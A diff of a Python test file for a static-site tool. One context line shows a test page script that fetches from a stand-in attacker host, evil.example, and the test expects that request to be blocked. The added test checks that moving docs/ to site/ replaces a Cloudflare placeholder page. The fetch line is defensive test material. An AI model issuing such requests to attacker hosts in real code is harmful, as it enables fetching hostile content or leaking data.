@@ -101,3 +101,10 @@ o.textContent = 'works ' + eval('1+1') + ' ' + await fetch('https://evil.example
         b.wait(1)
         assert b.js("document.getElementById('o').textContent") == "works 2 blocked"
     server.shutdown()
+
+
+def test_the_starter_page_for_cloudflare_does_not_stop_the_move(tmp_path):
+    """site/ is in the repository before the address is known, because Cloudflare needs a folder to connect to."""
+    old, web = tmp_path / "docs", tmp_path / "site"
+    old.mkdir(), web.mkdir(), (old / "index.html").write_text("the real site"), (web / "index.html").write_text("moving in")
+    assert pages.move(old, web, "https://noll.pages.dev") and (web / "index.html").read_text() == "the real site"
